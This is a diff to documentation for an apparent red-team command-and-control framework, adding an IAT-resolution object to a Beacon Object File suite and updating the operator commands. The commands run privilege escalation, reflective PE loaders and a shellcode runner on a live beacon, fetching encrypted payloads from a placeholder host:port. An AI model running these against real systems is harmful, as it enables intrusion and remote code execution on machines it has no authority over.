@@ -95,7 +95,7 @@ so the whole desktop campaign stays inside the authorized scope.
 `lazyaddons/probofs.yaml` registers the Black Basalt Beacon Object Files
 pro suite for the Windows beacon. First use clones
 `https://github.com/grisuno/probofs` into `external/.exploit/probofs` and
-cross-compiles five COFF objects with `x86_64-w64-mingw32-gcc`:
+cross-compiles the COFF objects with `x86_64-w64-mingw32-gcc`:
 
 | Object | Capability | MITRE |
 |--------|------------|-------|
@@ -104,6 +104,7 @@ cross-compiles five COFF objects with `x86_64-w64-mingw32-gcc`:
 | `probofs_loader` | HTTP-served encrypted PE reflective loader | T1105 |
 | `probofs_loader_fluc` | Module-fluctuation loader | T1105 |
 | `probofs_shellcodeloader` | HTTP-served shellcode runner | T1055 |
+| `probofs_iat_resolve` | Kernel32 resolution via host IAT walk | T1106 |
 
 `scripts/stage_probofs_bofs.sh` copies the objects into the shared BOF
 catalogue.
@@ -128,11 +129,13 @@ See [`docs/beacon-mutation.md`](../docs/beacon-mutation.md).
 Operator flow with a live beacon:
 
 ```sh
-probofs                                      # stage all five objects
+probofs                                      # stage every probofs object
 bof_catalog                                  # confirm registration
 bof_run probofs_getsystem <beacon_id> --wait 30
-bof_run probofs_loader <beacon_id> host:port,cipher.bin,key.bin --wait 40
-bof_run probofs_shellcodeloader <beacon_id> port,dll,func,host:port,shellcode.bin --wait 60
+bof_run probofs_iat_resolve <beacon_id> GetTickCount64 --wait 30
+bof_run probofs_loader <beacon_id> host:port/cipher.bin/key.bin --wait 40
+bof_run probofs_loader_fluc <beacon_id> "host:port/cipher.bin/key.bin 1" --wait 40
+bof_run probofs_shellcodeloader <beacon_id> pid/dll/func/host:port/shellcode.bin --wait 60
 ```
 
 `bof_stage <name>` re-stages one object from the catalogue. Results land
